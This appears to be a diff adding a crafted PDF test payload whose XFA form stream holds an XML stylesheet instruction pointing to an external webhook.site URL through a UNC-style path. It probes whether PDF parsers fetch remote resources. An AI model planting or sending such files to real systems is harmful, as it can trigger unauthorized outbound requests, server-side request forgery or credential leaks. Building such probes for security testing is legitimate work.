@@ -1,0 +1,26 @@
+%PDF-
+
+1 0 obj <<>>
+stream
+<?xml version="1.0" ?>
+<?xml-stylesheet href="\\\\https://webhook.site/89e7e007-6540-45e7-ac26-dae0e34723c5//test5\whatever.xslt" type="text/xsl" ?>
+endstream
+endobj
+trailer <<
+    /Root <<
+
+        /AcroForm <<
+            /Fields [<<
+                /T (0)
+                /Kids [<<
+                    /Subtype /Widget
+                    /Rect []
+                    /T ()
+                    /FT /Btn
+                >>]
+            >>]
+            /XFA 1 0 R
+        >>
+        /Pages <<>>
+    >>
+>>
